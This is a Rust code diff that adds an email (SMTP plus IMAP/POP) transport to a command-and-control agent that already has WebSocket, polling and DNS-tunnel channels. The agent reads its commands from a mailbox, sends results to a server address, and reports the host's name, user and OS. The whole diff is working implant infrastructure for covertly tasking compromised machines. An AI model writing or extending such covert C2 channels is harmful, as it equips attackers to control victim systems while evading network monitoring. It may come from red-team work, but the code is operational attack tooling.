@@ -15,6 +15,7 @@ use tokio_tungstenite::tungstenite::Message;
 
 mod dns_client;
 mod download;
+mod mail_client;
 
 #[derive(Parser)]
 struct Args {
@@ -34,6 +35,22 @@ struct Args {
     /// DNS tunnel sunucusu, ör. 127.0.0.1:5353; verilirse transport dns olur
     #[arg(long)]
     dns_server: Option<String>,
+    /// Mail gönderimi (SMTP), ör. 127.0.0.1:25
+    #[arg(long)]
+    mail_smtp: Option<String>,
+    /// Mail okuma: imap://host:port veya pop://host:port
+    #[arg(long)]
+    mail_read: Option<String>,
+    #[arg(long)]
+    mail_user: Option<String>,
+    #[arg(long)]
+    mail_pass: Option<String>,
+    /// Agent'ın kendi posta adresi (sunucu buraya yanıt/komut yollar)
+    #[arg(long)]
+    mail_address: Option<String>,
+    /// Sunucunun posta adresi (agent buraya gönderir)
+    #[arg(long)]
+    mail_server_address: Option<String>,
 }
 
 pub(crate) enum Event {
@@ -273,9 +290,10 @@ fn start_poll(rt: Arc<Runtime>) -> JoinHandle<()> {
     })
 }
 
-fn translate_outbound(agent_id: &str, value: &Value) -> Value {
+pub(crate) fn translate_outbound(agent_id: &str, value: &Value) -> Value {
     match value.get("type").and_then(Value::as_str) {
         Some(msg::DONE) => json!({
+            "type": msg::DONE,
             "agent": agent_id,
             "task": value.get("task").cloned().unwrap_or(Value::Null),
             "state": value.get("state").cloned().unwrap_or(Value::Null),
@@ -377,7 +395,7 @@ async fn main() {
         .unwrap_or_else(|| "agent".to_string());
     let host = std::env::var("COMPUTERNAME").unwrap_or_else(|_| agent_id.clone());
     let user = std::env::var("USERNAME").unwrap_or_else(|_| "user".to_string());
-    let hello = json!({
+    let mut hello = json!({
         "type": msg::HELLO,
         "token": token,
         "id": agent_id.clone(),
@@ -386,23 +404,50 @@ async fn main() {
         "os": std::env::consts::OS,
         "tags": args.tags,
     });
+    if let Some(mailbox) = &args.mail_address {
+        hello["mailbox"] = json!(mailbox);
+    }
 
+    let inferred_mail = args.mail_read.as_deref().and_then(|read| {
+        c2_mail::parse_read(read).ok().map(|(kind, _)| match kind {
+            c2_mail::ReadKind::Imap => "mail-imap",
+            c2_mail::ReadKind::Pop => "mail-pop",
+        })
+    });
     let transport = if args.transport.is_empty() {
         if args.dns_server.is_some() {
             "dns"
         } else {
-            "ws"
+            inferred_mail.unwrap_or("ws")
         }
     } else {
         args.transport.as_str()
     };
     let transport_dns = transport.eq_ignore_ascii_case("dns");
+    let transport_mail = transport.to_ascii_lowercase().starts_with("mail");
     if transport_dns && args.dns_server.is_none() {
         eprintln!("--transport dns icin --dns-server gerekli");
         std::process::exit(1);
     }
-    if !transport_dns && args.server.is_none() {
-        eprintln!("ws/http icin --server gerekli (veya --dns-server ile sadece dns)");
+    if transport_mail {
+        let absent: Vec<&str> = [
+            (args.mail_smtp.is_none(), "--mail-smtp"),
+            (args.mail_read.is_none(), "--mail-read"),
+            (args.mail_user.is_none(), "--mail-user"),
+            (args.mail_pass.is_none(), "--mail-pass"),
+            (args.mail_address.is_none(), "--mail-address"),
+            (args.mail_server_address.is_none(), "--mail-server-address"),
+        ]
+        .into_iter()
+        .filter_map(|(missing, flag)| missing.then_some(flag))
+        .collect();
+        if !absent.is_empty() {
+            eprintln!("mail icin eksik parametre: {}", absent.join(", "));
+            std::process::exit(1);
+        }
+    }
+    if !transport_dns && !transport_mail && args.server.is_none() {
+        eprintln!("ws/http icin --server gerekli (veya --dns-server / mail parametreleri)");
         std::process::exit(1);
     }
     let server_url = args.server.as_deref().unwrap_or("");
@@ -458,6 +503,23 @@ async fn main() {
         // The DNS loop only moves frames; task execution stays on the event
         // loop below, exactly like the WS and poll transports.
         tokio::spawn(dns_client::run(rt.clone(), server));
+    } else if transport_mail {
+        let config = c2_mail::MailConfig::new(
+            args.mail_smtp.as_deref().expect("checked above"),
+            args.mail_read.as_deref().expect("checked above"),
+            args.mail_user.as_deref().expect("checked above"),
+            args.mail_pass.as_deref().expect("checked above"),
+        )
+        .unwrap_or_else(|error| {
+            eprintln!("mail: {error}");
+            std::process::exit(1);
+        });
+        tokio::spawn(mail_client::run(
+            rt.clone(),
+            config,
+            args.mail_address.clone().expect("checked above"),
+            args.mail_server_address.clone().expect("checked above"),
+        ));
     } else if std::env::var("C2_FORCE_POLL").ok().as_deref() == Some("1") {
         let _poll = start_poll(rt.clone());
     } else {
